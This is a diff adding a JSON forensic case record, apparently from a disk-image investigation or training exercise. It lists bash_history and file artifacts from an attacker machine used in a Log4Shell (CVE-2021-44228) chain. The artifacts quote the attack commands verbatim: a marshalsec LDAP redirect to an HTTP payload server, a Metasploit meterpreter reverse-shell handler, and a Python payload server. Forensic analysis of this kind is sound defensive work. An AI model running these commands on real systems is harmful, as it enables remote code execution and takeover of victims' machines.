@@ -1,0 +1,38 @@
+{
+  "case_id": "case-46c5a3441e",
+  "schema_version": "ebs_v1",
+  "artifacts": [
+    {
+      "artifact_id": "artifact-01",
+      "evidence_type": "log_entry",
+      "description": "bash_history: java -cp marshalsec.jar LDAPRefServer http://192.168.191.253:8000/#Log4jRCE — LDAP redirection server for Log4Shell CVE-2021-44228. Redirects JNDI lookup from vulnerable Java process to attacker-controlled HTTP payload server at 192.168.191.253:8000.",
+      "source_tool": "ewf_mount_filesystem_analysis",
+      "timestamp": "2022-04-01T00:00:00Z",
+      "metadata": {}
+    },
+    {
+      "artifact_id": "artifact-02",
+      "evidence_type": "log_entry",
+      "description": "bash_history: msfconsole multi/handler with payload windows/x64/meterpreter/reverse_tcp lhost=192.168.191.253 lport=443; second handler lport=444 — active reverse shell listener configured and running on attacker machine. Two listener ports indicate staged or redundant C2 channel setup.",
+      "source_tool": "ewf_mount_filesystem_analysis",
+      "timestamp": "2022-04-01T00:00:00Z",
+      "metadata": {}
+    },
+    {
+      "artifact_id": "artifact-03",
+      "evidence_type": "file_metadata",
+      "description": "home/rafael/ contains: apache-log4j-rce-poc/ directory (proof-of-concept exploit for CVE-2021-44228), marshalsec/ directory with compiled marshalsec.jar — attack tools preinstalled and ready. Presence of compiled jar confirms tools were actively prepared for use, not merely downloaded.",
+      "source_tool": "ewf_mount_filesystem_analysis",
+      "timestamp": "2022-04-01T00:00:00Z",
+      "metadata": {}
+    },
+    {
+      "artifact_id": "artifact-04",
+      "evidence_type": "log_entry",
+      "description": "bash_history: python3 -m http.server — payload delivery server active on 192.168.191.253:8000 concurrent with LDAP server. This is the HTTP server that delivers the malicious Java class file (Log4jRCE) to the vulnerable target after LDAP redirection. Concurrent operation with marshalsec confirms active exploit chain execution.",
+      "source_tool": "ewf_mount_filesystem_analysis",
+      "timestamp": "2022-04-01T00:00:00Z",
+      "metadata": {}
+    }
+  ]
+}
